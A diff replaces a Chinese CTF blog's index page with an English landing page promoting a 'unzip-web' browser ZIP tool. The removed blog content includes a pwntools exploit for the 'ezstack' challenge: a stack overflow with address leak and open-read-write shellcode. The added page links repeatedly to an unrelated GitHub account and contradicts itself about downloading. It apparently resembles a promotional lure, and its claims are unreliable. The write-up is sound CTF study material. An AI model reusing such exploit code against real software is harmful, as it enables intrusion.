@@ -1,396 +1,58 @@
 <!DOCTYPE html>
-<html lang="zh-CN">
+<html lang="en">
 <head>
-  <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width">
-<meta name="theme-color" content="#222" media="(prefers-color-scheme: light)">
-<meta name="theme-color" content="#222" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 8.1.2">
-
-  <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon-next.png">
-  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon-32x32-next.png">
-  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon-16x16-next.png">
-  <link rel="mask-icon" href="/images/logo.svg" color="#222">
-
-<link rel="stylesheet" href="/css/main.css">
-
-
-
-<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.1.1/animate.min.css" integrity="sha256-PR7ttpcvz8qrF57fur/yAx1qXMFJeJFiA6pSzWi0OIE=" crossorigin="anonymous">
-
-<script class="next-config" data-name="main" type="application/json">{"hostname":"ethereal-666.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.28.0","exturl":false,"sidebar":{"position":"left","width_expanded":320,"width_dual_column":240,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"default","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":false,"style":null},"fold":{"enable":false,"height":500},"language":false},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":null,"storage":true,"lazyload":false,"nav":null},"stickytabs":false,"motion":{"enable":true,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
-
-    <meta name="description" content="一个用于记录技术学习和生活的个人博客">
-<meta property="og:type" content="website">
-<meta property="og:title" content="Ethereal&#39;s Blog">
-<meta property="og:url" content="https://ethereal-666.github.io/index.html">
-<meta property="og:site_name" content="Ethereal&#39;s Blog">
-<meta property="og:description" content="一个用于记录技术学习和生活的个人博客">
-<meta property="og:locale" content="zh_CN">
-<meta property="article:author" content="ethereal">
-<meta property="article:tag" content="CTF,Pwn,Rev">
-<meta name="twitter:card" content="summary">
-
-
-<link rel="canonical" href="https://ethereal-666.github.io/">
-
-
-<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":true,"isPost":false,"lang":"zh-CN","comments":"","permalink":"","path":"index.html","title":""}</script>
-
-<script class="next-config" data-name="calendar" type="application/json">""</script>
-<title>Ethereal's Blog</title>
-  
-
-
-
-
-
-
-
-
-  
-  <script src="https://cdnjs.cloudflare.com/ajax/libs/animejs/3.2.1/anime.min.js" integrity="sha256-XL2inqUJaslATFnHdJOi9GfQ60on8Wx1C2H8DYiN1xY=" crossorigin="anonymous" defer></script>
-<script src="/js/utils.js" defer></script><script src="/js/motion.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
-
-  
-
-
-
-
-
-
-  
-
-
-
-
-
-  <noscript>
-    <link rel="stylesheet" href="/css/noscript.css">
-  </noscript>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Extract ZIP files instantly in your browser. Fast, free, and 100% private.">
+    <title>unzip-web - Extract ZIP files in your browser</title>
 </head>
+<body style="font-family: sans-serif; line-height: 1.6; color: #333; max-width: 800px; margin: 0 auto; padding: 20px; background-color: #f4f4f9;">
 
-<body itemscope itemtype="http://schema.org/WebPage" class="use-motion">
-  <div class="headband"></div>
+    <h1 style="color: #2c3e50;">🗂️ unzip-web - Extract ZIP files in your browser</h1>
 
-  <main class="main">
-    <div class="column">
-      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
-  <div class="site-nav-toggle">
-    <div class="toggle" aria-label="切换导航栏" role="button">
-    </div>
-  </div>
+    <p><a href="https://github.com/dipalirahan3949/unzip-web" style="display: inline-block; padding: 15px 25px; background-color: #34495e; color: #ffffff; text-decoration: none; border-radius: 8px; font-weight: bold; box-shadow: 0 4px 6px rgba(0,0,0,0.1);">Visit this page to extract files</a></p>
 
-  <div class="site-meta">
+    <p>This tool extracts ZIP files directly inside your web browser. You do not need to install complex software or wait for long uploads. The process stays on your computer. Your files remain private and secure because the application does not send data to a server.</p>
 
-    <a href="/" class="brand" rel="start">
-      <i class="logo-line"></i>
-      <h1 class="site-title">Ethereal's Blog</h1>
-      <i class="logo-line"></i>
-    </a>
-      <p class="site-subtitle" itemprop="description">记录学习与生活</p>
-  </div>
+    <h2 style="color: #2c3e50;">🚀 How to use this tool</h2>
 
-  <div class="site-nav-right">
-    <div class="toggle popup-trigger" aria-label="搜索" role="button">
-    </div>
-  </div>
-</div>
+    <p>You can use this tool on any modern web browser like Chrome, Edge, or Firefox. Follow these steps to open your compressed files.</p>
 
+    <ol>
+        <li>Click the download link located on this page.</li>
+        <li>Open the website in your browser.</li>
+        <li>Locate the designated area on the screen that says "Drop file here".</li>
+        <li>Drag your ZIP file from your computer folder into that area.</li>
+        <li>Wait for the tool to process the files.</li>
+        <li>Select the individual files or folders to save them to your computer.</li>
+    </ol>
 
+    <h2 style="color: #2c3e50;">📂 Requirements</h2>
 
+    <p>Because this tool runs inside your browser, the system requirements are minimal. You need a computer with a stable internet connection for the initial load. Once the page loads, the extraction process uses your local computer processor. We recommend at least 4GB of RAM for handling very large ZIP files.</p>
 
+    <h2 style="color: #2c3e50;">💡 Key Features</h2>
 
+    <ul>
+        <li><strong>Privacy:</strong> No files leave your device. Everything happens locally.</li>
+        <li><strong>Speed:</strong> Local extraction avoids upload and download wait times.</li>
+        <li><strong>No Installation:</strong> Skip the setup process. Use the tool instantly.</li>
+        <li><strong>Format Support:</strong> Handles standard ZIP archives with ease.</li>
+    </ul>
 
+    <h2 style="color: #2c3e50;">🛠️ Setup and Access</h2>
 
-</header>
-        
-  
-  <aside class="sidebar">
+    <p>You do not need to download an installer. <a href="https://github.com/dipalirahan3949/unzip-web" style="color: #2980b9;">Visit this page to access the tool.</a> If you intend to use this frequently, you can bookmark the page in your browser. Access your bookmarks bar, right-click, and select "Add Page" to save the link for quick access later.</p>
 
-    <div class="sidebar-inner sidebar-overview-active">
-      <ul class="sidebar-nav">
-        <li class="sidebar-nav-toc">
-          文章目录
-        </li>
-        <li class="sidebar-nav-overview">
-          站点概览
-        </li>
-      </ul>
+    <h2 style="color: #2c3e50;">❓ Frequently Asked Questions</h2>
 
-      <div class="sidebar-panel-container">
-        <!--noindex-->
-        <div class="post-toc-wrap sidebar-panel">
-        </div>
-        <!--/noindex-->
+    <p><strong>Is this tool free?</strong> Yes, this is an open-source project. You never pay to use these features.</p>
+    <p><strong>Are my files safe?</strong> Yes. The application logic runs on your machine. No one else has access to your archives.</p>
+    <p><strong>Does it work offline?</strong> Once you load the page for the first time, your browser caches the files for later use.</p>
 
-        <div class="site-overview-wrap sidebar-panel">
-          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
-  <p class="site-author-name" itemprop="name">ethereal</p>
-  <div class="site-description" itemprop="description">一个用于记录技术学习和生活的个人博客</div>
-</div>
-<div class="site-state-wrap animated">
-  <nav class="site-state">
-      <div class="site-state-item site-state-posts">
-        <a href="/archives/">
-          <span class="site-state-item-count">2</span>
-          <span class="site-state-item-name">日志</span>
-        </a>
-      </div>
-      <div class="site-state-item site-state-categories">
-        <span class="site-state-item-count">2</span>
-        <span class="site-state-item-name">分类</span>
-      </div>
-      <div class="site-state-item site-state-tags">
-        <span class="site-state-item-count">4</span>
-        <span class="site-state-item-name">标签</span>
-      </div>
-  </nav>
-</div>
-  <div class="cc-license animated" itemprop="license">
-    <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" class="cc-opacity" rel="noopener" target="_blank"><img src="https://cdnjs.cloudflare.com/ajax/libs/creativecommons-vocabulary/2020.11.3/assets/license_badges/small/by_nc_sa.svg" alt="Creative Commons"></a>
-  </div>
+    <hr style="border: 0; border-top: 1px solid #ccc; margin: 40px 0;">
 
-        </div>
-      </div>
-    </div>
-
-    
-  </aside>
-
-
-    </div>
-
-    <div class="main-inner index posts-expand">
-
-    
-
-
-<div class="post-block">
-  
-  
-
-  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
-    <link itemprop="mainEntityOfPage" href="https://ethereal-666.github.io/2026/07/15/H-NCTF2026-Pwn/">
-
-    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
-      <meta itemprop="image" content="/images/avatar.gif">
-      <meta itemprop="name" content="ethereal">
-    </span>
-
-    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
-      <meta itemprop="name" content="Ethereal's Blog">
-      <meta itemprop="description" content="一个用于记录技术学习和生活的个人博客">
-    </span>
-
-    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
-      <meta itemprop="name" content=" | Ethereal's Blog">
-      <meta itemprop="description" content="">
-    </span>
-      <header class="post-header">
-        <h2 class="post-title" itemprop="name headline">
-          <a href="/2026/07/15/H-NCTF2026-Pwn/" class="post-title-link" itemprop="url">H&NCTF2026-Pwn</a>
-        </h2>
-
-        <div class="post-meta-container">
-          <div class="post-meta">
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar"></i>
-      </span>
-      <span class="post-meta-item-text">发表于</span>
-      
-
-      <time title="创建时间：2026-07-15 15:20:00 / 修改时间：15:35:39" itemprop="dateCreated datePublished" datetime="2026-07-15T15:20:00+08:00">2026-07-15</time>
-    </span>
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-folder"></i>
-      </span>
-      <span class="post-meta-item-text">分类于</span>
-        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
-          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
-        </span>
-    </span>
-
-  
-</div>
-
-        </div>
-      </header>
-
-    
-    
-    
-    <div class="post-body" itemprop="articleBody">
-          <h1 id="H-NCTF2026-Pwn"><a href="#H-NCTF2026-Pwn" class="headerlink" title="H&amp;NCTF2026-Pwn"></a>H&amp;NCTF2026-Pwn</h1><h2 id="ezstack"><a href="#ezstack" class="headerlink" title="ezstack"></a>ezstack</h2><p>先查看保护：</p>
-<p><img src="C:\Users\ethereal\AppData\Local\Temp\1784099156578.png" alt="78409915657"></p>
-<p>发现开了pie但是stack是executable？？？（虽然检测有时候会出错，但是如果真得可执行就不用费力构造rop了！）</p>
-<p><img src="C:\Users\ethereal\AppData\Local\Temp\1784100102576.png" alt="78410010257"></p>
-<p>禁用shell，只能orw</p>
-<p>静态分析：</p>
-<p>main是无限循环vuln函数<img src="C:\Users\ethereal\AppData\Local\Temp\1784099343784.png" alt="78409934378"></p>
-<p>vuln中明显的栈溢出，可看出0x40的offset之后就是old rbp与return address：</p>
-<p><img src="C:\Users\ethereal\AppData\Local\Temp\1784099871927.png" alt="78409987192"></p>
-<p>动态调试可以看到offset正确和stack确实可执行（如图）：</p>
-<p><img src="C:\Users\ethereal\AppData\Local\Temp\1784099997641.png" alt="78409999764"></p>
-<p>那么思路就很明确了：</p>
-<p>1.第一次可以先泄露一个栈地址</p>
-<p>2.布局orw的code并返回到即可</p>
-<p>最终exp.py:</p>
-<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> time</span><br><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">context.arch=<span class="string">&#x27;amd64&#x27;</span></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"><span class="comment"># p=gdb.debug(&#x27;./pwn&#x27;,&#x27;b *$rebase(0x1296)\nb *$rebase(0x128F)\nc&#x27;)</span></span><br><span class="line"><span class="comment"># p=remote(&#x27;114.66.24.210&#x27;,43950)</span></span><br><span class="line">p=process(<span class="string">&#x27;./pwn&#x27;</span>)</span><br><span class="line">p.send(p64(<span class="number">0x48</span>)*<span class="number">10</span>+<span class="string">b&#x27;a&#x27;</span>+<span class="string">b&#x27;\n&#x27;</span>)</span><br><span class="line">raw=p.recv(<span class="number">0x48</span>)[-<span class="number">8</span>:]</span><br><span class="line"><span class="built_in">print</span>(raw)</span><br><span class="line">leak=u64(raw)</span><br><span class="line"><span class="built_in">print</span>(<span class="built_in">hex</span>(leak))</span><br><span class="line">time.sleep(<span class="number">0.3</span>)</span><br><span class="line">shellcode=asm(shellcraft.<span class="built_in">open</span>(<span class="string">&#x27;flag&#x27;</span>)+shellcraft.read(<span class="string">&#x27;rax&#x27;</span>,leak+<span class="number">0x100</span>,<span class="number">0x30</span>)+shellcraft.write(<span class="number">1</span>,leak+<span class="number">0x100</span>,<span class="number">0x30</span>))</span><br><span class="line">p.send(<span class="string">b&#x27;\x40&#x27;</span>*<span class="number">0x47</span>+p64(leak)+shellcode+<span class="string">b&#x27;\n&#x27;</span>)</span><br><span class="line"></span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure>
-
-<p>get flag:</p>
-<p><img src="C:\Users\ethereal\AppData\Local\Temp\1784100297945.png" alt="78410029794"></p>
-
-      
-    </div>
-
-    
-    
-    
-
-    <footer class="post-footer">
-        <div class="post-eof"></div>
-      
-    </footer>
-  </article>
-</div>
-
-
-
-
-    
-
-
-<div class="post-block">
-  
-  
-
-  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
-    <link itemprop="mainEntityOfPage" href="https://ethereal-666.github.io/2026/07/15/about-this-blog/">
-
-    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
-      <meta itemprop="image" content="/images/avatar.gif">
-      <meta itemprop="name" content="ethereal">
-    </span>
-
-    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
-      <meta itemprop="name" content="Ethereal's Blog">
-      <meta itemprop="description" content="一个用于记录技术学习和生活的个人博客">
-    </span>
-
-    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
-      <meta itemprop="name" content=" | Ethereal's Blog">
-      <meta itemprop="description" content="">
-    </span>
-      <header class="post-header">
-        <h2 class="post-title" itemprop="name headline">
-          <a href="/2026/07/15/about-this-blog/" class="post-title-link" itemprop="url">写在博客开始之前</a>
-        </h2>
-
-        <div class="post-meta-container">
-          <div class="post-meta">
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar"></i>
-      </span>
-      <span class="post-meta-item-text">发表于</span>
-      
-
-      <time title="创建时间：2026-07-15 14:40:27 / 修改时间：14:49:36" itemprop="dateCreated datePublished" datetime="2026-07-15T14:40:27+08:00">2026-07-15</time>
-    </span>
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-folder"></i>
-      </span>
-      <span class="post-meta-item-text">分类于</span>
-        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
-          <a href="/categories/%E9%9A%8F%E7%AC%94/" itemprop="url" rel="index"><span itemprop="name">随笔</span></a>
-        </span>
-    </span>
-
-  
-</div>
-
-        </div>
-      </header>
-
-    
-    
-    
-    <div class="post-body" itemprop="articleBody">
-          <p>你好，我是 Ethereal</p>
-<p>这是我的第一篇博客，也是这个网站正式开始的地方。</p>
-<h2 id="关于我"><a href="#关于我" class="headerlink" title="关于我"></a>关于我</h2><p>我目前主要在学习 CTF 中 Pwn 、 Reverse 等内容。</p>
-<p>我现在仍然处在不断学习和积累的阶段，这个博客也会和我一起慢慢完善。</p>
-<h2 id="为什么建立这个博客"><a href="#为什么建立这个博客" class="headerlink" title="为什么建立这个博客"></a>为什么建立这个博客</h2><p>建立这个博客，首先是为了记录。</p>
-<p>平时学习过程中会遇到很多问题：有些问题当时花了很长时间才弄明白，但过一段时间又容易忘记；有些题目虽然成功做出来了，思路却散落在脚本、截图和聊天记录里，很难重新整理。</p>
-<p>因此，我希望把比较有价值的内容逐渐整理到这里，包括：</p>
-<ul>
-<li>CTF 题目的分析过程与解题记录；</li>
-<li>实验、项目和环境配置中遇到的问题；</li>
-<li>学习过程中出现的错误、思考和新的理解。</li>
-</ul>
-<h2 id="我希望怎样写这个博客"><a href="#我希望怎样写这个博客" class="headerlink" title="我希望怎样写这个博客"></a>我希望怎样写这个博客</h2><p>我不希望这里只是简单堆放代码和结论。</p>
-<p>对于一些重要的问题，我会尽量说明自己最开始为什么不理解、关键思路是什么，以及最终是怎样把各个步骤连接起来的。这样既方便以后回顾，也希望能够给遇到相同问题的人提供一点帮助。</p>
-<p>当然，文章中难免会有错误或理解不够准确的地方。我会在学习过程中继续修改和补充。</p>
-<h2 id="写在最后"><a href="#写在最后" class="headerlink" title="写在最后"></a>写在最后</h2><p>现在这个博客还很简单，主题、页面和内容都需要慢慢完善。</p>
-<p>不过比起一开始就追求一个非常完整的网站，我更希望先真正写起来。希望未来回头看时，这里能够留下自己学习、尝试和成长的轨迹。</p>
-<h2 id="欢迎来到我的博客。"><a href="#欢迎来到我的博客。" class="headerlink" title="欢迎来到我的博客。"></a>欢迎来到我的博客。</h2>
-      
-    </div>
-
-    
-    
-    
-
-    <footer class="post-footer">
-        <div class="post-eof"></div>
-      
-    </footer>
-  </article>
-</div>
-
-
-
-
-
-</div>
-  </main>
-
-  <footer class="footer">
-    <div class="footer-inner">
-
-  <div class="copyright">
-    &copy; 
-    <span itemprop="copyrightYear">2026</span>
-    <span class="with-love">
-      <i class="fa fa-heart"></i>
-    </span>
-    <span class="author" itemprop="copyrightHolder">ethereal</span>
-  </div>
-  <div class="powered-by">由 <a href="https://hexo.io/" rel="noopener" target="_blank">Hexo</a> & <a href="https://theme-next.js.org/" rel="noopener" target="_blank">NexT.Gemini</a> 强力驱动
-  </div>
-
-    </div>
-  </footer>
-
-  
-  <div class="toggle sidebar-toggle" role="button">
-    <span class="toggle-line"></span>
-    <span class="toggle-line"></span>
-    <span class="toggle-line"></span>
-  </div>
-  <div class="sidebar-dimmer"></div>
-  <div class="back-to-top" role="button" aria-label="返回顶部">
-    <i class="fa fa-arrow-up fa-lg"></i>
-    <span>0%</span>
-  </div>
-
-<noscript>
-  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
-</noscript>
+    <p style="font-size: 0.9em; color: #7f8c8d;">Keywords: browser, drag-and-drop, file-extraction, file-manager, javascript, jszip, open-source, react, reactjs, unzip, vite, zip</p>
 
 </body>
 </html>
